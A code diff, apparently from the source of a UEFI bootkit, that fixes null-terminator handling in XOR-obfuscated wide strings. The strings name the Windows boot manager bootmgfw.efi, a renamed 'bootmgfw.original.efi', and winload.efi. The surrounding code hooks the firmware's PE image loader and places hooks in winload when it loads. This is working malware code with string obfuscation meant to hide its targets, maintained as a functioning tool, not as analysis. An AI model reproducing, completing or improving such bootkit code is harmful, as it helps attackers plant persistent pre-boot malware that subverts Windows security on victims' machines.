@@ -27,9 +27,10 @@ static void build_boot_paths() noexcept
 		0x5C^7, 0x65^7, 0x66^7, 0x69^7, 0x5C^7,
 		0x6D^7, 0x69^7, 0x63^7, 0x72^7, 0x6F^7, 0x73^7, 0x6F^7, 0x66^7, 0x74^7, 0x5C^7,
 		0x62^7, 0x6F^7, 0x6F^7, 0x74^7, 0x5C^7,
-		0x62^7, 0x6F^7, 0x6F^7, 0x74^7, 0x6D^7, 0x67^7, 0x66^7, 0x77^7, 0x2E^7, 0x65^7, 0x66^7, 0x69^7, 0x00^7
+		0x62^7, 0x6F^7, 0x6F^7, 0x74^7, 0x6D^7, 0x67^7, 0x66^7, 0x77^7, 0x2E^7, 0x65^7, 0x66^7, 0x69^7
 	};
-	for (int i = 0; i < 33; ++i) g_bootmgfw_path[i] = p1[i] ^ 7;
+	for (int i = 0; i < 32; ++i) g_bootmgfw_path[i] = p1[i] ^ 7;
+	g_bootmgfw_path[32] = 0;
 	// L"\\efi\\microsoft\\boot\\bootmgfw.original.efi"
 	constexpr CHAR16 p2[] = {
 		0x5C^7, 0x65^7, 0x66^7, 0x69^7, 0x5C^7,
@@ -37,9 +38,10 @@ static void build_boot_paths() noexcept
 		0x62^7, 0x6F^7, 0x6F^7, 0x74^7, 0x5C^7,
 		0x62^7, 0x6F^7, 0x6F^7, 0x74^7, 0x6D^7, 0x67^7, 0x66^7, 0x77^7, 0x2E^7,
 		0x6F^7, 0x72^7, 0x69^7, 0x67^7, 0x69^7, 0x6E^7, 0x61^7, 0x6C^7, 0x2E^7,
-		0x65^7, 0x66^7, 0x69^7, 0x00^7
+		0x65^7, 0x66^7, 0x69^7
 	};
-	for (int i = 0; i < 42; ++i) g_orig_path[i] = p2[i] ^ 7;
+	for (int i = 0; i < 41; ++i) g_orig_path[i] = p2[i] ^ 7;
+	g_orig_path[41] = 0;
 	g_paths_built = true;
 }
 
@@ -98,9 +100,10 @@ namespace
         const auto ret_val = load_pe_image_hk.target<load_pe_img_fn>()(file_info, a2, img, img_size, a5, a6, a7, a8, a9, a10,
                                                                  a11, a12, a13, a14, a15);
 
-        const CHAR16 wl_enc[] = { 'w'^5,'i'^5,'n'^5,'l'^5,'o'^5,'a'^5,'d'^5,'.'^5,'e'^5,'f'^5,'i'^5,0 };
+        const CHAR16 wl_enc[] = { 'w'^5,'i'^5,'n'^5,'l'^5,'o'^5,'a'^5,'d'^5,'.'^5,'e'^5,'f'^5,'i'^5 };
         CHAR16 wl_dec[12];
-        for (int i = 0; i < 12; ++i) wl_dec[i] = static_cast<CHAR16>(wl_enc[i] ^ 5);
+        for (int i = 0; i < 11; ++i) wl_dec[i] = static_cast<CHAR16>(wl_enc[i] ^ 5);
+        wl_dec[11] = 0;
         if (file_info->name().contains(wl_dec))
         {
             winload::place_hooks(*img);
